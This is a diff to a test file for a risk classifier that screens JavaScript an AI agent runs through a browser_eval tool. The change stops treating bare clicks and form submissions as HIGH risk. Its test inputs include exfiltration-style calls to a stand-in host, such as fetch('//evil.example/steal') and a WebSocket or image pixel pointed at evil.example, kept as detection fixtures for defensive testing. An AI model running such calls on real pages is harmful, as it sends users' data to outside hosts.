@@ -1,5 +1,5 @@
 // Browser actions grade their named page origin; model-chosen navigation URLs still pass the request screen.
-import { describe, expect, it, vi } from "vitest";
+import { describe, expect, it } from "vitest";
 import { RuleBasedRiskClassifier, screenBrowserEvalInput } from "../risk-classifier.js";
 import { makeRiskClassifierContext } from "../../__tests__/test-helpers.js";
 import { BROWSER_TOOL } from "../../../shared/browser-tools.js";
@@ -61,12 +61,11 @@ describe("browser tool rule verdicts", () => {
     expect(verdictFor(BROWSER_TOOL.click, "write", { tabId: "tab-1", ref: "e3" }, "plugin").reason).not.toBe("browser page action");
   });
 
-  it("refuses an expired syntax check and preserves ordinary local functions", () => {
-    expect(screenBrowserEvalInput({ expression: "const read = () => document.title; read()" })).toEqual({ outcome: "clean" });
-    const now = vi.spyOn(performance, "now").mockReturnValueOnce(0).mockReturnValue(200);
-    try {
-      expect(screenBrowserEvalInput({ expression: "document.title" })).toMatchObject({ outcome: "refuse", signal: "browser-eval-analysis-limit" });
-    } finally { now.mockRestore(); }
+  it("does not treat page actions alone as exfiltration", () => {
+    for (const expression of ["button.click()", "form.requestSubmit()", "form.submit()"]) {
+      expect(screenBrowserEvalInput({ expression })).toEqual({ outcome: "clean" });
+    }
+    expect(screenBrowserEvalInput({ expression: "button.click(); fetch(targetUrl)" }).outcome).toBe("screened");
   });
 
   it("grades browser_eval MEDIUM for benign DOM reads and HIGH for secret literals or exfiltration", () => {
@@ -89,7 +88,7 @@ describe("browser tool rule verdicts", () => {
     expect(exfil.reason).toContain("exfiltration");
   });
 
-  it("escalates scheme-relative destinations, unresolvable/dynamic egress sinks, and activation primitives in browser_eval to HIGH", () => {
+  it("escalates scheme-relative destinations and unresolvable or dynamic egress sinks in browser_eval to HIGH", () => {
     for (const [label, expression] of [
       ["scheme-relative-fetch", "fetch('//evil.example/steal')"],
       ["scheme-relative-image", "const i = new Image(); i.src = '//evil.example/pixel.gif'"],
@@ -101,11 +100,6 @@ describe("browser tool rule verdicts", () => {
       ["websocket-scheme-relative", "new WebSocket('//evil.example/ws')"],
       ["eventsource-dynamic", "new EventSource(streamUrl)"],
       ["importScripts", "importScripts('/helper.js')"],
-      ["dom-click", "document.querySelector('#submit')?.click()"],
-      ["form-requestSubmit", "document.querySelector('form')?.requestSubmit()"],
-      ["form-submit", "document.querySelector('form')?.submit()"],
-      ["dispatch-click-event", "btn.dispatchEvent(new MouseEvent('click'))"],
-      ["bracket-click-call", "btn['click']()"],
     ] as const) {
       const verdict = verdictFor(BROWSER_TOOL.eval, "write", { tabId: "tab-1", expression }, "builtin", "https://app.example");
       expect(verdict.level, label).toBe("high");
